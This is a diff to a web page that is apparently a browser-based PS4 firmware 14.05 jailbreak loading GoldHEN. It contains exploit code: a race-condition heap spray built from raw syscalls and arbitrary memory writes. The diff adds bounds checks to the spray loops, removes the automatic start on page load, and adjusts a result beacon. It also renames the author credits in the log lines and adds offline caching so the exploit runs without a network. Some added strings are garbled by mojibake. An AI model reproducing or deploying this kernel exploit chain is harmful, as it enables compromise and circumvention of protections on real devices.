-                    for(var dm=1; dm<18; dm++) raceCalls.push(sprayCalls[dm]);
+                    for(var dm=1; dm<18 && dm<sprayCalls.length; dm++) raceCalls.push(sprayCalls[dm]);
                     for(var sc=0; sc<0; sc++) raceCalls.push({num:41,args:[fd398]});
                     raceCalls.push({num:41,args:[fd398],save:rig2.F+0x08n});
-                    for(var sw=18; sw<115; sw++) raceCalls.push(sprayCalls[sw]);
+                    for(var sw=18; sw<115 && sw<sprayCalls.length; sw++) raceCalls.push(sprayCalls[sw]);
                     var TS=PAD+0xf00n;
                     RW.write64(TS,0n); RW.write64(TS+8n,1000000n);
                     var postCalls=[];
@@ -1742,8 +2064,6 @@ function run(){
 var __started=false;
 function __go(){ if(__started) return; __started=true; try{ var b=document.getElementById("b"); b.className="off"; b.disabled=true; }catch(e){} setTimeout(run,0); }
 document.getElementById("b").onclick=__go;
-// Auto-start after the output panel is ready.
-window.addEventListener("load", function(){ setTimeout(__go, 1200); }, {once:true});
 
 </script>
 <script>
@@ -1785,7 +2105,7 @@ window.addEventListener("load", function(){ setTimeout(__go, 1200); }, {once:tru
   function sendTail(reason) {
     try {
       var txt = "KEX14 " + reason + " attempt=" + (window.__kexAttempt || 1) + "\n" + lines.join("\n") + "\n";
-      if (navigator.sendBeacon) navigator.sendBeacon("/result", txt);
+      if (navigator.sendBeacon) navigator.sendBeacon("result", txt);
     } catch (e) {}
   }
   function statusFor(tag, detail) {
@@ -1795,7 +2115,7 @@ window.addEventListener("load", function(){ setTimeout(__go, 1200); }, {once:tru
       if (barEl) barEl.className = "ok";
       if (fillEl) fillEl.style.width = "100%";
       if (goldBtn) goldBtn.textContent = "GOLDHEN // LOADED";
-      addLine("KEX  GoldHEN launched", "ok");
+      addLine("INSOMNIA  GoldHEN launched", "ok");
       return;
     }
     if (/ERR|FAIL|ABORT|MISS|NOMATCH|THREW|MISMATCH/i.test(tag + " " + s)) {
@@ -1833,14 +2153,14 @@ window.addEventListener("load", function(){ setTimeout(__go, 1200); }, {once:tru
 
   var m = /PlayStation/.test(navigator.userAgent || "");
   setSt("READY", "");
-  addLine("MANSOOR0X  //  PS4 14.05  //  GoldHEN", "dim");
-  addLine("KEX  app " + (m ? "PS4 browser" : navigator.userAgent || "browser") + "  //  attempt " + window.__kexAttempt, "dim");
-  addLine("MANSOOR0X  automatic start enabled", "dim");
+  addLine("THEGAMINGMASTER THE GAMING MASTER //  PS4 14.05  //  GoldHEN v2.4b19.2", "dim");
+  addLine("THEGAMINGMASTER app " + (m ? "PS4 browser" : navigator.userAgent || "browser") + "  //  attempt " + window.__kexAttempt, "dim");
+  addLine("THEGAMINGMASTER press ROOT to run userland + kernel + GoldHEN", "dim");
 
   if (btn) {
     btn.addEventListener("click", function () {
       setSt("RUN", "run");
-      addLine("KEX  ROOT pressed - wait, do not close or reload", "warn");
+      addLine("THEGAMINGMASTER ROOT pressed - wait, do not close or reload", "warn");
     });
   }
   window.addEventListener("error", function (e) {
@@ -1852,5 +2172,41 @@ window.addEventListener("load", function(){ setTimeout(__go, 1200); }, {once:tru
   });
 })();
 </script>
+
+<script>
+/* Offline cache status (legacy AppCache; available only in supporting browsers). */
+(function () {
+  if (!("applicationCache" in window)) return;
+  var appCache = window.applicationCache;
+  var log = document.getElementById("log");
+  function note(message) {
+    if (!log) return;
+    var row = document.createElement("div");
+    row.textContent = "OFFLINE CACHE  " + message;
+    row.style.cssText = "color:#b9a0d8;font-size:10px;line-height:1.5;word-break:break-word";
+    log.appendChild(row);
+  }
+  appCache.addEventListener("cached", function () {
+    note("READY Ã¢â‚¬â€ this page is available offline.");
+  }, false);
+  appCache.addEventListener("updateready", function () {
+    try { appCache.swapCache(); } catch (e) {}
+    note("UPDATED Ã¢â‚¬â€ cached version is ready.");
+  }, false);
+  appCache.addEventListener("obsolete", function () {
+    note("Manifest is obsolete; reload while online.");
+  }, false);
+  appCache.addEventListener("error", function () {
+    note("CACHE ERROR Ã¢â‚¬â€ check that cache.appcache is served as text/cache-manifest.");
+  }, false);
+  appCache.addEventListener("noupdate", function () {
+    note("UP TO DATE.");
+  }, false);
+  if (appCache.status === appCache.CACHED) note("READY Ã¢â‚¬â€ offline cache is available.");
+  else if (appCache.status === appCache.UNCACHED) note("Waiting for the first online cache download.");
+})();
+</script>
+
 </body>
 </html>
+
